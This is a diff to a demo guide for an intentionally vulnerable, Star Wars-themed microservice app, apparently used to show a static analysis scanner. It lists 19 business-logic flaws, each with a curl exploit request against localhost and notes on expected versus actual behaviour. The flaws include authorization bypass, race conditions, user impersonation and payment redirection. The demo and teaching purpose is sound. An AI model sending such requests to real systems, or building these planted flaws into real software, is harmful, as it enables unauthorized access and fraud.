@@ -438,142 +438,214 @@ npx -y endorctl container scan --image=<image>:latest --path=/path/to/repo --os-
 
 ### Business Logic Detection (AI SAST)
 
-**Key Demo Story:** "14 business logic vulnerabilities across 5 services that rule-based SAST tools completely miss — authorization bypasses, race conditions, IDOR flaws, and missing approval workflows. Only AI SAST can reason about what the code *should* do vs. what it *actually* does."
+**Key Demo Story:** "19 business logic vulnerabilities across 5 services featuring explicit source-to-sink data flows that rule-based SAST tools completely miss. AI SAST traces attacker-controlled JSON fields through to dangerous operations — firing commands, database writes, payment processing, and state mutations."
 
-**Why business logic matters:** Traditional SAST finds `eval()` and SQL concatenation. AI SAST finds "any user can fire the superlaser" and "vendor payments go to unverified bank accounts." These are the vulnerabilities that cause real breaches.
+**Why business logic matters:** Traditional SAST finds `eval()` and SQL concatenation. AI SAST traces the full data flow: "a client-supplied `authorization_level` field controls whether the superlaser fires" and "an attacker-supplied `bank_account` field goes directly to the payment gateway." These are the vulnerabilities that cause real breaches.
 
-#### Weapons-Control (Go) — Authorization Bypass & Race Conditions
+**CWEs:** CWE-841 (Improper Enforcement of Behavioral Workflow), CWE-367 (TOCTOU Race Condition), CWE-639 (Authorization Bypass Through User-Controlled Key), CWE-862 (Missing Authorization)
+
+#### Weapons-Control (Go) — Client-Supplied Auth Level, TOCTOU, State Manipulation (6 vulns)
 
 ```bash
-# 1. Firing authorization bypass — no rank check on manual override
+# 1. Manual override with client-supplied auth level (CWE-841)
+# Source: authorization_level from JSON → Sink: firing decision + exec.Command
 curl -X POST http://localhost:8081/api/weapons/manual-override \
   -H "Content-Type: application/json" \
   -H "Authorization: Bearer $TROOPER_TOKEN" \
-  -d '{"target": "alderaan", "power_level": 100}'
-# Expected: Should require COMMANDER or higher rank
-# Actual: Any authenticated user can fire the superlaser
+  -d '{"target_id": "alderaan", "authorization_level": 5, "operator": "trooper_1138", "justification": "test"}'
+# Expected: Auth level should come from the server-side session, not the request
+# Actual: Client supplies authorization_level=5 which grants full firing power
+#         and triggers ExecuteFiringSequence + exec.Command logging
 
-# 2. Cooldown timer race condition — rapid-fire bypass
+# 2. Rapid fire TOCTOU race condition (CWE-367)
+# Source: target_id from JSON → Sink: ExecuteFiringSequence (global lastFireTime without mutex)
 for i in {1..5}; do
   curl -X POST http://localhost:8081/api/weapons/rapid-fire \
+    -H "Content-Type: application/json" \
     -H "Authorization: Bearer $VADER_TOKEN" \
-    -d '{"target": "rebel_fleet", "burst_count": 3}' &
+    -d '{"target_id": "rebel_fleet", "power_setting": 80}' &
 done
-# Expected: Cooldown timer should prevent firing more than once per interval
-# Actual: Concurrent requests bypass the cooldown check
+# Expected: Cooldown timer should prevent firing more than once per 30s
+# Actual: All 5 requests read the same stale lastFireTime and fire simultaneously
 
-# 3. Power allocation without bounds
+# 3. Unbounded power allocation (CWE-841)
+# Source: system_name + percentage from JSON → Sink: allocatedPower global map
 curl -X POST http://localhost:8081/api/weapons/power-allocation \
+  -H "Content-Type: application/json" \
   -H "Authorization: Bearer $TARKIN_TOKEN" \
-  -d '{"reactor_id": "main", "power_level": 999999}'
-# Expected: Power level should be bounded to reactor capacity
-# Actual: Accepts any value, including negative numbers
+  -d '{"system_name": "superlaser", "percentage": 999999}'
+# Expected: Percentage should be bounded to reactor capacity
+# Actual: Accepts any value — total allocation can exceed 100% of reactor capacity
+
+# 4. Target coordinate override without clearance check (CWE-862)
+# Source: target_id + new_coordinates from JSON → Sink: targetCoordinatesDB + LockTarget + exec.Command
+curl -X POST http://localhost:8081/api/weapons/target-override \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TROOPER_TOKEN" \
+  -d '{"target_id": "coruscant", "new_coordinates": [125.4, -33.7, 88.1], "operator": "trooper_1138"}'
+# Expected: Should require targeting officer clearance
+# Actual: Any authenticated user can redirect any target's coordinates
+
+# 5. Shield control — attacker disables shields (CWE-841)
+# Source: sector + action from JSON → Sink: shieldState map + exec.Command("shield-ctl")
+curl -X POST http://localhost:8081/api/weapons/shield-control \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TROOPER_TOKEN" \
+  -d '{"sector": "north", "action": "disable"}'
+# Expected: Shield disable should require COMMANDER authorization
+# Actual: Any user can disable shields for any sector
+
+# 6. Maintenance mode manipulation (CWE-841)
+# Source: system + mode from JSON → Sink: maintenanceState map + os.WriteFile()
+curl -X POST http://localhost:8081/api/weapons/maintenance-mode \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TROOPER_TOKEN" \
+  -d '{"system": "superlaser", "mode": "disabled"}'
+# Expected: Maintenance mode changes should require engineering officer approval
+# Actual: Any user can put any weapons system into any mode
 ```
 
-#### Crew-Management (Python) — Self-Promotion & IDOR
+#### Crew-Management (Python) — Self-Promotion, Unauthorized Transfers, Salary Manipulation (4 vulns)
 
 ```bash
-# 4. Clearance level self-promotion
-curl -X PUT http://localhost:8082/api/crew/update-clearance \
+# 7. Clearance self-promotion via raw SQL (CWE-841)
+# Source: new_clearance from JSON → Sink: UPDATE crew_members SET clearance_level
+curl -X POST http://localhost:8082/api/crew/update-clearance \
+  -H "Content-Type: application/json" \
   -H "Authorization: Bearer $TROOPER_TOKEN" \
-  -d '{"user_id": "trooper_1138", "new_clearance": "EMPEROR"}'
+  -d '{"personnel_id": 1138, "new_clearance": "EMPEROR"}'
 # Expected: Only superior officers can promote clearance
-# Actual: Users can elevate their own clearance level
+# Actual: Any user sets any clearance level via raw SQL update
 
-# 5. Duty roster swap without mutual consent
-curl -X POST http://localhost:8082/api/crew/swap-duty \
+# 8. Unauthorized personnel transfer (CWE-862)
+# Source: new_department + new_station from JSON → Sink: raw SQL UPDATE crew_members
+curl -X POST http://localhost:8082/api/crew/transfer \
+  -H "Content-Type: application/json" \
   -H "Authorization: Bearer $TROOPER_TOKEN" \
-  -d '{"my_shift": "night_watch", "target_user": "vader", "target_shift": "day_command"}'
-# Expected: Both parties must approve the swap
-# Actual: One-sided swap — the target is not consulted
+  -d '{"personnel_id": 42, "new_department": "Imperial Intelligence", "new_station": "Emperor Throne Room"}'
+# Expected: Transfers should require HR or commanding officer authorization
+# Actual: Any user can transfer any crew member to any department/station
 
-# 6. Personnel record access without department check (IDOR)
-curl -X GET http://localhost:8082/api/crew/personnel/emperor_001/records \
-  -H "Authorization: Bearer $TROOPER_TOKEN"
-# Expected: Only HR or same-department officers can view records
-# Actual: Any authenticated user can view any personnel record by ID
+# 9. Unauthorized leave approval — attacker approves 365 days (CWE-841)
+# Source: days from JSON → Sink: INSERT INTO leave_approvals with status='APPROVED'
+curl -X POST http://localhost:8082/api/crew/approve-leave \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TROOPER_TOKEN" \
+  -d '{"personnel_id": 42, "leave_type": "imperial_holiday", "days": 365}'
+# Expected: Only supervisors/HR can approve leave; should have day limits
+# Actual: Any user approves any leave for any personnel — hardcoded 'APPROVED' status
+
+# 10. Salary manipulation (CWE-841)
+# Source: new_salary from JSON → Sink: UPDATE crew_members SET bank_account
+curl -X POST http://localhost:8082/api/crew/salary-adjustment \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TROOPER_TOKEN" \
+  -d '{"personnel_id": 1138, "new_salary": 9999999}'
+# Expected: Salary changes require HR approval and have bounds
+# Actual: Any user can set any crew member's salary to any value
 ```
 
-#### Comms-Relay (Node.js) — Priority Escalation & IDOR
+#### Comms-Relay (Node.js) — Priority Escalation, Sender Impersonation, Encryption Downgrade (4 vulns)
 
 ```bash
-# 7. Message priority escalation
+# 11. Priority escalation to bypass queue (CWE-841)
+# Source: priority from body → Sink: Message.create() with EMPEROR_DIRECT bypass
 curl -X POST http://localhost:8083/api/comms/send-priority \
+  -H "Content-Type: application/json" \
   -H "Authorization: Bearer $TROOPER_TOKEN" \
-  -d '{"message": "false alarm", "priority": "FLASH", "channel": "command"}'
-# Expected: FLASH priority should require COMMANDER rank or higher
-# Actual: Any user can send FLASH priority messages
+  -d '{"sender": "trooper_1138", "recipient": "all", "content": "false alarm", "priority": "EMPEROR_DIRECT"}'
+# Expected: EMPEROR_DIRECT priority should require emperor-level clearance
+# Actual: Any user can set EMPEROR_DIRECT, bypassing the queue and pushing to all stations
 
-# 8. Broadcast without rate limiting
-for i in {1..100}; do
-  curl -X POST http://localhost:8083/api/comms/broadcast-alert \
-    -H "Authorization: Bearer $TROOPER_TOKEN" \
-    -d '{"alert": "Test alert '$i'", "scope": "station-wide"}' &
-done
-# Expected: Rate limiting should prevent broadcast spam
-# Actual: No rate limit — single user can flood all channels
+# 12. Sender impersonation (CWE-639)
+# Source: sender_id from body → Sink: Message.create({sender: sender_id})
+curl -X POST http://localhost:8083/api/comms/impersonate-sender \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TROOPER_TOKEN" \
+  -d '{"sender_id": "emperor_palpatine", "message": "Execute Order 66", "channel": "COMMAND-PRIMARY"}'
+# Expected: Sender should be derived from authenticated session
+# Actual: Any user sends messages as any other user — stored with impersonated sender
 
-# 9. Message recall without sender verification (IDOR)
-curl -X DELETE http://localhost:8083/api/comms/recall/MSG-00042 \
-  -H "Authorization: Bearer $TROOPER_TOKEN"
-# Expected: Only the original sender can recall a message
-# Actual: Any user can recall any message by ID
+# 13. Encryption level downgrade (CWE-841)
+# Source: encryption_level from body → Sink: Message.updateMany() sets encryptionStatus
+curl -X POST http://localhost:8083/api/comms/modify-encryption \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TROOPER_TOKEN" \
+  -d '{"channel_id": "DS-1-PRIMARY", "encryption_level": "none"}'
+# Expected: Only comms officers should modify encryption; "none" should be blocked
+# Actual: Any user can downgrade any channel's encryption to "none"
+
+# 14. Broadcast flood via repeat_count (CWE-841)
+# Source: repeat_count from body → Sink: loop creating N messages, each pushed to all stations
+curl -X POST http://localhost:8083/api/comms/broadcast-alert \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TROOPER_TOKEN" \
+  -d '{"sender": "trooper_1138", "message": "Spam", "alert_level": "red", "repeat_count": 10000}'
+# Expected: repeat_count should have an upper bound or rate limit
+# Actual: Creates 10,000 broadcasts — each pushed to all relay stations
 ```
 
-#### Imperial-Gateway (Java) — Session Fixation & Lockout Bypass
+#### Imperial-Gateway (Java) — User Impersonation & Permission Self-Grant (2 vulns)
 
 ```bash
-# 10. Session fixation on role change
-# Step 1: Capture session token as low-privilege user
-TOKEN=$(curl -s -X POST http://localhost:8080/api/auth/login \
-  -d '{"username": "trooper_1138", "password": "empire2024"}' | jq -r '.token')
-# Step 2: Admin promotes the user
-curl -X POST http://localhost:8080/api/auth/promote \
-  -H "Authorization: Bearer $ADMIN_TOKEN" \
-  -d '{"username": "trooper_1138", "new_role": "COMMANDER"}'
-# Step 3: Old token now has COMMANDER access — session ID not regenerated
-curl http://localhost:8080/api/admin/dashboard -H "Authorization: Bearer $TOKEN"
+# 15. User impersonation via JWT (CWE-639)
+# Source: target_user from body → Sink: generateAuthToken(target) returns valid JWT
+curl -X POST http://localhost:8080/api/auth/impersonate \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TROOPER_TOKEN" \
+  -d '{"target_user": "emperor"}'
+# Expected: Impersonation should require ADMIN or EMPEROR role
+# Actual: Any authenticated user gets a valid JWT for any user including emperor
+# Response includes: impersonation_token, target_role, clearance_level
 
-# 11. Account lockout bypass via case variation
-for variant in "vader" "Vader" "VADER" "vAdEr" "VaDeR"; do
-  curl -X POST http://localhost:8080/api/auth/login \
-    -d "{\"username\": \"$variant\", \"password\": \"wrong\"}"
-done
-# Expected: 5 failed attempts should lock the account
-# Actual: Each case variation has its own counter — 25 attempts before lockout
+# 16. Permission self-grant (CWE-862)
+# Source: permissions + clearance_level from body → Sink: user.setRole(), user.setIsAdmin(true)
+curl -X POST http://localhost:8080/api/auth/update-permissions \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TROOPER_TOKEN" \
+  -d '{"username": "trooper_1138", "permissions": ["ADMIN", "EMPEROR"], "clearance_level": 10}'
+# Expected: Only administrators can grant permissions
+# Actual: Any user grants themselves ADMIN + EMPEROR permissions
+#         setIsAdmin(true) and setIsEmperor(true) are called automatically
 ```
 
-#### Supply-Chain (Java) — Missing Approvals & Double-Spend
+#### Supply-Chain (Java) — Inventory Zeroing, Payment Redirect, Requisition Override (3 vulns)
 
 ```bash
-# 12. Inventory adjustment without approval workflow
-curl -X POST http://localhost:8085/api/supply/adjust-inventory \
+# 17. Inventory zeroing via native SQL (CWE-841)
+# Source: quantity_change from body → Sink: UPDATE supply_items SET quantity = quantity + <value>
+curl -X POST http://localhost:8085/api/supply/inventory/adjust \
+  -H "Content-Type: application/json" \
   -H "Authorization: Bearer $LOGISTICS_TOKEN" \
-  -d '{"item": "kyber_crystals", "adjustment": -5000, "reason": "shrinkage"}'
-# Expected: Large adjustments should require supervisory approval
-# Actual: Any logistics user can adjust any quantity with no approval
+  -d '{"item_name": "kyber_crystals", "quantity_change": -999999, "reason": "accounting error"}'
+# Expected: Large negative adjustments should require supervisory approval
+# Actual: Zeroes out entire inventory — no bounds check, no approval workflow
 
-# 13. Procurement double-spend race condition
-for i in {1..3}; do
-  curl -X POST http://localhost:8085/api/supply/purchase-order \
-    -H "Authorization: Bearer $LOGISTICS_TOKEN" \
-    -d '{"order_id": "PO-2024-0042", "vendor": "kuat_drive_yards", "amount": 500000}' &
-done
-# Expected: Duplicate order_id should be rejected (idempotency)
-# Actual: All three requests succeed — triple payment for same order
-
-# 14. Vendor payment to unverified account
+# 18. Vendor payment redirect (CWE-841)
+# Source: bank_account + routing_number from body → Sink: restTemplate.postForObject() to payment gateway
 curl -X POST http://localhost:8085/api/supply/vendor-payment \
+  -H "Content-Type: application/json" \
   -H "Authorization: Bearer $LOGISTICS_TOKEN" \
-  -d '{"vendor_id": "kuat_drive_yards", "amount": 1000000, "bank_account": "ATTACKER_ACCT_999"}'
+  -d '{"vendor_id": "kuat_drive_yards", "amount": 1000000, "bank_account": "ATTACKER_ACCT_999", "routing_number": "ATTACKER_RTN_123", "invoice_reference": "INV-2024-0042"}'
 # Expected: Bank account should be verified against vendor's registered account
-# Actual: Payment sent to any account specified in the request
+# Actual: Payment sent to attacker's account via restTemplate.postForObject()
+#         — no verification against vendor records, funds immediately transferred
+
+# 19. Requisition amount override (CWE-841)
+# Source: approved_amount from body → Sink: UPDATE requisitions + INSERT vendor_payments triggering payment
+curl -X POST http://localhost:8085/api/supply/requisition/approve \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $LOGISTICS_TOKEN" \
+  -d '{"requisition_id": "REQ-2024-0001", "approved_amount": 99999999}'
+# Expected: Approved amount should be validated against original requisition value
+# Actual: Any amount accepted — becomes the payment amount with no bounds check
+#         Triggers INSERT into vendor_payments for the full approved_amount
 ```
 
 **Talking points:**
-- "Rule-based SAST finds `eval()` and string concatenation. AI SAST finds 'any trooper can fire the superlaser' and 'vendor payments go to unverified bank accounts.' These are the vulnerabilities that cause actual breaches."
-- "14 business logic flaws across 5 services, 4 languages. Authorization bypasses, race conditions, IDOR, missing approval workflows. No signatures, no patterns — AI SAST reasons about what the code *should* enforce."
-- "The double-spend race condition in procurement (#13) and the session fixation (#10) are the kinds of findings that survive code review by experienced developers. They require understanding the security invariant, not just the syntax."
+- "Rule-based SAST finds `eval()` and string concatenation. AI SAST traces the full source-to-sink data flow — 'a client-supplied `authorization_level` field controls whether the superlaser fires' and 'an attacker-supplied `bank_account` field goes directly to the payment gateway.' These are the vulnerabilities that cause actual breaches."
+- "19 business logic flaws across 5 services, 4 languages. CWE-841, CWE-367, CWE-639, CWE-862. Every one features an explicit attacker-controlled input flowing to a dangerous operation — no signatures, no patterns, just AI reasoning about what the code *should* enforce."
+- "The TOCTOU race condition (#2), the sender impersonation (#12), and the vendor payment redirect (#18) are the kinds of findings that survive code review by experienced developers. They require understanding the data flow and the security invariant, not just the syntax."
 
 ---
 
@@ -706,12 +778,12 @@ Quick reference for which services to show for which scan modules:
 
 | Service | Language | Best For Demoing |
 |---------|----------|-----------------|
-| **supply-chain** | Java | SQL injection (11 instances), payment security (PCI violations), command injection, SSTI, XXE, secrets, business logic (inventory adjustment without approval, double-spend race condition, unverified vendor payments) |
+| **supply-chain** | Java | SQL injection (11 instances), payment security (PCI violations), command injection, SSTI, XXE, secrets, business logic (inventory zeroing via native SQL, vendor payment redirect to attacker account, requisition amount override) |
 | **command-center** | React | DOM XSS (eval, dangerouslySetInnerHTML, new Function), prototype pollution, admin backdoor |
-| **imperial-gateway** | Java | SCA (Log4Shell, Struts2, 24 vulnerable deps), cross-repo SAST, hardcoded secrets, business logic (session fixation on role change, account lockout bypass) |
-| **weapons-control** | Go | Command injection via exec.Command, cross-repo SAST, hardcoded credentials in debug endpoints, business logic (firing auth bypass, cooldown race condition, unbounded power allocation) |
-| **crew-management** | Python/Flask | SQL injection, eval/exec, pickle deserialization, LDAP injection, cross-repo SAST, business logic (clearance self-promotion, duty swap without consent, personnel IDOR) |
-| **comms-relay** | Node.js | eval(), SSTI (EJS), NoSQL injection ($where), JWT algorithm confusion, malware deps, business logic (priority escalation, broadcast flooding, message recall IDOR) |
+| **imperial-gateway** | Java | SCA (Log4Shell, Struts2, 24 vulnerable deps), cross-repo SAST, hardcoded secrets, business logic (user impersonation via JWT generation, permission self-grant with ADMIN/EMPEROR escalation) |
+| **weapons-control** | Go | Command injection via exec.Command, cross-repo SAST, hardcoded credentials in debug endpoints, business logic (manual override with client-supplied auth level, TOCTOU race condition on rapid fire, unbounded power allocation, target coordinate override, shield disable, maintenance mode manipulation) |
+| **crew-management** | Python/Flask | SQL injection, eval/exec, pickle deserialization, LDAP injection, cross-repo SAST, business logic (clearance self-promotion via raw SQL, unauthorized personnel transfer, unauthorized leave approval, salary manipulation) |
+| **comms-relay** | Node.js | eval(), SSTI (EJS), NoSQL injection ($where), JWT algorithm confusion, malware deps, business logic (priority escalation to EMPEROR_DIRECT, sender impersonation, encryption level downgrade, broadcast flood via repeat_count) |
 | **life-support** | C#/.NET | XXE, BinaryFormatter deserialization, SQL injection, SSRF, command injection |
 | **docking-bay** | Python/Django | SQL injection, YAML deserialization, template injection, cross-repo SAST |
 | **targeting-ai** | Python/ML | AI governance, LLM prompt injection chains, unsafe model loading, MCP config, AI model discovery (4 real HuggingFace models + OpenAI gpt-4 + Anthropic claude-3-opus) |
@@ -748,7 +820,7 @@ Use this flow when the customer is specifically interested in PR-level security 
 2. **Frontend UI** (3 min) — browse the dashboard, show service status
 3. **SCA deep dive** (5 min) — walk through `pom.xml` deps, highlight Log4Shell reachability, show cross-repo dep on `imperial-common`
 4. **AI SAST — traditional findings** (5 min) — SQL injection, command injection, XSS, deserialization across languages
-5. **AI SAST — business logic** (3 min) — mass assignment in supply-chain, admin backdoor in command-center, debug endpoints exposing credentials in weapons-control, plus 14 new business logic findings: firing auth bypass, clearance self-promotion, double-spend race condition, IDOR on personnel records and message recall
+5. **AI SAST — business logic** (3 min) — mass assignment in supply-chain, admin backdoor in command-center, debug endpoints exposing credentials in weapons-control, plus 19 business logic findings with explicit source→sink data flows: manual override with client-supplied auth level, clearance self-promotion via raw SQL, sender impersonation, user impersonation via JWT, inventory zeroing, vendor payment redirect
 6. **Cross-repo SAST** (5 min) — trace taint from service endpoint → cross_repo_service → shared library → vulnerable sink. Show safe alternatives exist but aren't used.
 7. **AI Security Code Review** (7 min) — walk through 3-4 PRs showing inline review comments: #83 (Java/RCE), #91 (Python/AI), #95 (Infra), #88 (React/XSS). Emphasize multi-language coverage and actionable remediation.
 8. **Secrets detection** (3 min) — show secrets in source, config, CI/CD, K8s ConfigMaps, Terraform, key files
